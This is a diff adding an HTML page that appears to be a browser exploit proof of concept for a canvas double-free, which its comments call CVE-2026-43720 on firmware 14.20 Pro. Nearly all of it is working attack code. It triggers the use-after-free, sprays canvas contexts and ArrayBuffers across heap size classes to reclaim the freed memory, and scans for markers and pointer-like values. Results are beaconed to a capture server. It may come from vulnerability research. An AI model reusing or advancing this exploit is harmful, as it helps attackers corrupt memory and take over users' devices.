@@ -1,0 +1,218 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F4E canvas double-free size sweep</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F4E: double-free -> ArrayBuffer size sweep (14.20 Pro)</pre>
+<script>
+'use strict';
+/*
+  F4E: CVE-2026-43720 double-free -> ArrayBuffer RECLAIM size sweep.
+  Based on f4-canvas-doublefree.html phase E (p635d adapted). f4 on FW
+  14.20 Pro (elanonimo832, 2026-12-19): double-free fires, markers write+
+  verify, alias canvas freed+GC, but 500x768B 0xCC AB spray did NOT reclaim
+  (E-RESULT no markers, E-NO-CROSS). Hypothesis: wrong size class.
+
+  This variant: same trigger/markers/free/GC, then sprays ArrayBuffer
+  across 18 size classes (64..2048, 30 each, RAW no fill so pre-free
+  marker bytes survive in the reclaimed slot), scans every AB for the
+  marker doubles and pointer-like doubles, reports WHICH size class hit.
+  Then definitive overlap test: write unique doubles through the dangling
+  innerE and scan all ABs — a hit inside an AB = true double-free overlap.
+
+  Beacons: image /beacon/F4E-<tag>?d=... (serve.py capture route).
+  CRASH_CLASS: HIGH — synchronous beacons, run cold, one boot per attempt.
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+function bk(tag, d) {
+  var msg = tag + (d !== undefined ? ' ' + String(d).slice(0, 800) : '');
+  say(msg);
+  try {
+    new Image().src = '/beacon/F4E-' + encodeURIComponent(tag) +
+      '?d=' + encodeURIComponent(String(d === undefined ? '' : d).slice(0, 800));
+  } catch (e) {}
+}
+bk('START', navigator.userAgent.slice(0, 90));
+
+function f64hex(v) {
+  try {
+    var buf = new ArrayBuffer(8);
+    new Float64Array(buf)[0] = v;
+    var u = new Uint32Array(buf);
+    return ((u[1] >>> 0).toString(16)).padStart(8, '0') +
+           ((u[0] >>> 0).toString(16)).padStart(8, '0');
+  } catch (e) { return 'ERR'; }
+}
+function isPointerLike(v) {
+  if (typeof v !== 'number' || v !== v) return false;
+  var buf = new ArrayBuffer(8);
+  new Float64Array(buf)[0] = v;
+  var hi = new Uint32Array(buf)[1];
+  return (hi >= 0xFFFF8000 && hi < 0xFFFFFFFF) ||
+         (hi >= 0x7F000000 && hi <= 0x7FFFFFFF) ||
+         (hi >= 0x00007F00 && hi <= 0x00007FFF);
+}
+function triggerUAF() {
+  var inner = null;
+  var cv = document.createElement('canvas');
+  cv.width = 1; cv.height = 1;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {
+    get: function () { inner = cv.getContext('2d'); return true; }
+  });
+  try { cv.getContext('bitmaprenderer', opts); } catch (e) {}
+  return inner;
+}
+
+/* Phase 0 */
+var tc = document.createElement('canvas');
+if (!tc.getContext('bitmaprenderer')) { bk('DEAD', 'no bmr'); throw new Error('no bmr'); }
+bk('P0', 'bmr OK');
+tc = null;
+
+/* ============ TRIGGER + MARKERS + FREE (f4 phase E) ============ */
+bk('E-START', 'double-free size sweep');
+var innerE = triggerUAF();
+if (!innerE) {
+  bk('E-FAIL', 'no inner');
+} else {
+  var sprayE = [];
+  for (var i = 0; i < 200; i++) {
+    var c = document.createElement('canvas');
+    c.width = 1; c.height = 1;
+    var ctx = c.getContext('2d');
+    if (ctx) sprayE.push({ ctx: ctx, canvas: c });
+  }
+  bk('E-SPRAY', sprayE.length);
+
+  var SENTE = 8888.5;
+  try { innerE.lineWidth = SENTE; } catch (e) { bk('E-WRITE-ERR', e.message); }
+  var aliasE = -1;
+  for (var i = 0; i < sprayE.length; i++) {
+    if (sprayE[i].ctx.lineWidth === SENTE) { aliasE = i; break; }
+  }
+  bk('E-ALIAS', aliasE >= 0 ? 'spray[' + aliasE + ']' : 'NONE');
+
+  if (aliasE >= 0) {
+    innerE.setTransform(0xDEAD, 0xBEEF, 0xCAFE, 0xBABE, 0xF00D, 0xFACE);
+    innerE.lineWidth = 0x41414141;
+    innerE.miterLimit = 0x42424242;
+    innerE.shadowBlur = 0x43434343;
+    innerE.shadowOffsetX = 0x44444444;
+    innerE.shadowOffsetY = 0x45454545;
+    innerE.lineDashOffset = 0x46464646;
+    bk('E-MARKED', 'wrote 0xDEAD..0x46464646');
+
+    try {
+      bk('E-VERIFY', 'alias.lw=' + sprayE[aliasE].ctx.lineWidth +
+        ' alias.ml=' + sprayE[aliasE].ctx.miterLimit);
+    } catch (e) { bk('E-VERIFY', 'ERR'); }
+
+    /* Free the alias canvas */
+    var aliasCanvas = sprayE[aliasE].canvas;
+    sprayE[aliasE].canvas = null;
+    sprayE[aliasE].ctx = null;
+    if (aliasCanvas.parentNode) aliasCanvas.parentNode.removeChild(aliasCanvas);
+    aliasCanvas.width = 0;
+    aliasCanvas.height = 0;
+    aliasCanvas = null;
+
+    for (var gc = 0; gc < 200; gc++) {
+      try { new ArrayBuffer(65536); } catch (e) { break; }
+    }
+    bk('E-FREED', 'alias canvas freed + GC');
+
+    try {
+      var lwCheck = innerE.lineWidth;
+      bk('E-INNER-CHECK', 'lw=' + lwCheck + ' (still alive)');
+    } catch (e) {
+      bk('E-INNER-CHECK', 'CRASH:' + e.message);
+    }
+
+    /* ============ SIZE SWEEP ============ */
+    var SIZES = [64, 96, 128, 160, 192, 224, 256, 320, 384, 448,
+                 512, 640, 768, 896, 1024, 1280, 1536, 2048];
+    var PER = 30;
+    var abSpray = [];   /* flat list */
+    var abSize = [];    /* parallel: size of each AB */
+    for (var s = 0; s < SIZES.length; s++) {
+      for (var i = 0; i < PER; i++) {
+        var ab = new ArrayBuffer(SIZES[s]);   /* RAW, no fill: keep marker bytes */
+        abSpray.push(ab);
+        abSize.push(SIZES[s]);
+      }
+    }
+    bk('E-AB-SPRAY', abSpray.length + ' ABs across ' + SIZES.length + ' size classes (raw)');
+
+    var MARKERS = [0xDEAD, 0xBEEF, 0xCAFE, 0xBABE, 0xF00D, 0xFACE,
+                   0x41414141, 0x42424242, 0x43434343, 0x44444444,
+                   0x45454545, 0x46464646];
+    var hitSize = -1, hitIdx = -1, hitKind = '';
+    for (var i = 0; i < abSpray.length; i++) {
+      var view = new Float64Array(abSpray[i]);
+      for (var j = 0; j < view.length; j++) {
+        var v = view[j];
+        for (var m = 0; m < MARKERS.length; m++) {
+          if (v === MARKERS[m]) {
+            hitSize = abSize[i]; hitIdx = i; hitKind = 'MARKER';
+            bk('E-HIT', 'size=' + hitSize + ' AB[' + i + '][' + j + ']=0x' +
+              MARKERS[m].toString(16) + ' hex=' + f64hex(v));
+            var dump = [];
+            for (var k = 0; k < Math.min(view.length, 24); k++) dump.push('[' + k + ']=' + f64hex(view[k]));
+            bk('E-DUMP', 'size=' + hitSize + ' ' + dump.join(' '));
+            break;
+          }
+        }
+        if (hitKind) break;
+        if (!hitKind && isPointerLike(v)) {
+          hitSize = abSize[i]; hitIdx = i; hitKind = 'PTR';
+          bk('E-HIT', 'size=' + hitSize + ' AB[' + i + '][' + j + ']=PTR hex=' + f64hex(v));
+          var dump2 = [];
+          for (var k = 0; k < Math.min(view.length, 24); k++) dump2.push('[' + k + ']=' + f64hex(view[k]));
+          bk('E-DUMP', 'size=' + hitSize + ' ' + dump2.join(' '));
+          break;
+        }
+      }
+      if (hitKind) break;
+    }
+    if (!hitKind) bk('E-RESULT', 'no marker/ptr in any size class — sweep missed');
+
+    /* ============ DEFINITIVE OVERLAP: cross-write through dangling inner ============ */
+    var W1 = 1337.7331, W2 = 2468.13579, W3 = 3141.59265;
+    try {
+      innerE.lineWidth = W1;
+      innerE.miterLimit = W2;
+      innerE.globalAlpha = W3;
+      bk('E-XWRITE', 'wrote ' + W1 + '/' + W2 + '/' + W3 + ' through innerE');
+    } catch (e) { bk('E-XWRITE', 'CRASH:' + e.message); }
+
+    var crossHits = {};
+    for (var i = 0; i < abSpray.length; i++) {
+      var view = new Float64Array(abSpray[i]);
+      for (var j = 0; j < view.length; j++) {
+        var v = view[j];
+        if (v === W1 || v === W2 || v === W3) {
+          var sz = abSize[i];
+          crossHits[sz] = (crossHits[sz] || 0) + 1;
+          if (!crossHits['dumped_' + sz]) {
+            crossHits['dumped_' + sz] = 1;
+            var dump3 = [];
+            for (var k = 0; k < Math.min(view.length, 24); k++) dump3.push('[' + k + ']=' + f64hex(view[k]));
+            bk('E-CROSS-DUMP', 'size=' + sz + ' AB[' + i + '] ' + dump3.join(' '));
+          }
+        }
+      }
+    }
+    var cs = [];
+    for (var k in crossHits) { if (k.indexOf('dumped_') !== 0) cs.push(k + ':' + crossHits[k]); }
+    bk('E-CROSS', cs.length ? 'OVERLAP size classes -> ' + cs.join(' ') : 'no cross-write visible in any AB');
+  }
+}
+bk('DONE', 'size sweep complete');
+</script>
+</body>
+</html>
